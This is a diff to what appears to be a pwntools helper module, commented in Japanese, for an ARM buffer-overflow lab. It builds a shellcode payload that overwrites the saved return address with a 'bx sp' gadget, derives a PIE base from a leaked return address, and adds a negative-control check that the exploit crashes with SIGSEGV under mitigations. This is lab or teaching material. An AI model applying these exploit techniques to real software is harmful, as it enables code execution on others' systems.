@@ -190,7 +190,14 @@ def preflight(binary_name: str, expect) -> bool:
 
 def make_payload() -> bytes:
     """Lv1〜Lv3 で使う共通のペイロード（260 バイト + `bx sp` のアドレス + コード）。"""
-    return flat(b"A" * OFF_PC, p32(GADGET_JUMP_SP), shellcode())
+    addr = gadget_address() if os.path.exists(binary("hello_armhf")) else GADGET_JUMP_SP
+    return flat(b"A" * OFF_PC, p32(addr), shellcode())
+
+
+def pie_from_ret(elf, leaked_ret: int) -> int:
+    """戻り先のリーク値から PIE ベースを導出する（main と同じ 4KB ページにあることを利用。T148）。"""
+    page = elf.symbols["main"] & ~0xFFF
+    return leaked_ret - (page | (leaked_ret & 0xFFF))
 
 
 def runs_code(name: str) -> bool:
@@ -206,6 +213,20 @@ def runs_code(name: str) -> bool:
         log.info(f"{name}: rc={rc}（{EXIT_CODE} でない＝コードまで届いていない）")
         return False
     return True
+
+
+def crashes_with_segv(name: str) -> bool:
+    """陰性対照: 同じペイロードを撃って `SIGSEGV`（`rc == -11`）で止まることを確かめる（T347）。
+
+    単に `not runs_code(name)` とすると、`rc == 0`（正常終了）やタイムアウト・`SIGABRT` も
+    「PIE/NX で止まった証拠」に化けるため、`rc == -11` を明示的に要求する。
+    """
+    out, rc = send_and_collect(spawn(name), make_payload(), timeout=8, decode=False, block=False)
+    if rc is None:
+        log.failure(f"{name}: 8 秒以内に終了せずタイムアウト（out={len(out)}B）")
+        return False
+    log.info(f"{name}: rc={rc}（期待値: -11 = SIGSEGV）")
+    return rc == -11
 
 
 # ---- libc（ret2libc 用）-----------------------------------------------------
@@ -245,6 +266,7 @@ __all__ = [
     "clean",
     "clean_addr",
     "context",
+    "crashes_with_segv",
     "elf_facts",
     "find_gadget",
     "flat",
@@ -256,6 +278,7 @@ __all__ = [
     "log",
     "make_payload",
     "p32",
+    "pie_from_ret",
     "preflight",
     "process",
     "read_guest",
